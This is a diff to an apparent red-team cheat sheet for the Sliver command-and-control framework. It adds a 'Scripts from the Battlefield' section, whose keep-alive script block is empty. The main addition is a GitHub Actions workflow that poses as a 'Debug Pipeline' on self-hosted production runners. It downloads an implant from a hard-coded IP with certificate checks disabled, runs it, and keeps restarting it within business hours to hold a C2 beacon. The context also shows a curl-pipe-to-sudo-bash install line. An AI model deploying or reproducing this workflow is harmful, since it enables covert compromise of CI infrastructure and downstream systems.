@@ -53,6 +53,9 @@ curl https://sliver.sh/install|sudo bash
   - [Misc](#misc)
     - [Install Extension From Local](#install-extension-from-local)
     - [Install Extension Using Armory](#install-extension-using-armory)
+  - [Scripts from the Battlefield](#scripts-from-the-battlefield)
+    - [Linux keep alive service](#linux-keep-alive-service)
+    - [Infect GitHub runner using a GitHub Action](#infect-github-runner-using-a-github-action)
 
 
 ## Sliver Service
@@ -279,3 +282,88 @@ armory install .net-execute
 armory install .net-pivot
 armory install .net-recon
 ```
+
+
+## Scripts from the Battlefield
+
+### Linux keep alive service
+The service consists of three parts, a bash script, a service and a timer to schedule the keep alive process. 
+
+```bash
+```
+
+
+### Infect GitHub runner using a GitHub Action
+
+Script to run within GitHub Action to add a Sliver implant and get C2 beacon from self hosted runner
+
+```
+name: 'Install and run Sliver implant'
+
+on:
+  schedule: 
+    # Each job runs for 5h > 7:00 first time 12:00 next run till 17:00. implant maybe alive for 6h so we have a overlapping window
+    # during lunchtime but make sure that we stay within "business" times till 18:00.
+    - cron: '0 7 * * 1-5'
+    - cron: '0 12 * * 1-5'
+  workflow_dispatch:
+
+jobs:
+  infect_runner:
+    name: "Debug Pipeline"
+    runs-on: [ self-hosted, linux, X64, default, prd ]
+    
+    steps:
+      - name: 'Download & run implant'
+        shell: bash
+        run: |
+          sudo -i
+          cd /tmp
+          curl -ko implant https://34.76.180.226/iGZOuiYe/FANCY_SHAKER
+          chmod +x implant
+
+          # Function to stop the implant and exit the pipeline
+          cleanup() {
+            echo "$(date '+%Y-%m-%d %H:%M:%S') - Stopping implant and exiting..."
+            pkill -f ./implant
+            exit 0
+          }
+
+          # Function to start and monitor the implant process
+          start_implant() {
+            echo "$(date '+%Y-%m-%d %H:%M:%S') - Starting implant ..."
+            ./implant &
+            IMPLANT_PID=$!
+            echo "$(date '+%Y-%m-%d %H:%M:%S') - Implant is now running with PID ${IMPLANT_PID} and starting to monitor the process"
+          }
+
+          # Initialize IMPLANT_PID with NONE
+          IMPLANT_PID=NONE
+
+          # Set end time to 5.5 hours
+          end_time=$(( $(date +%s) + 19800 ))  # 19800 seconds is 5.5 hours
+
+          # Start and init monitoring of the implant process
+          start_implant
+
+          while [ $(date +%s) -lt $end_time ]; do
+            # Monitor if the implant process is still running
+            if ! kill -0 $IMPLANT_PID 2>/dev/null; then
+              echo "$(date '+%Y-%m-%d %H:%M:%S') - Implant stopped unexpectedly, restarting..."
+              start_implant
+            fi
+
+            echo "$(date '+%Y-%m-%d %H:%M:%S') - Left implant monitoring but might still be running with PID ${IMPLANT_PID}"
+
+            current_time=$(date +%s)
+            # Check if the end time is reached
+            if [ $current_time -ge $end_time ]; then
+              echo "$(date '+%Y-%m-%d %H:%M:%S') - End time reached, stopping implant..." 
+              cleanup
+              break
+            fi
+            sleep 10
+          done
+```
+
+
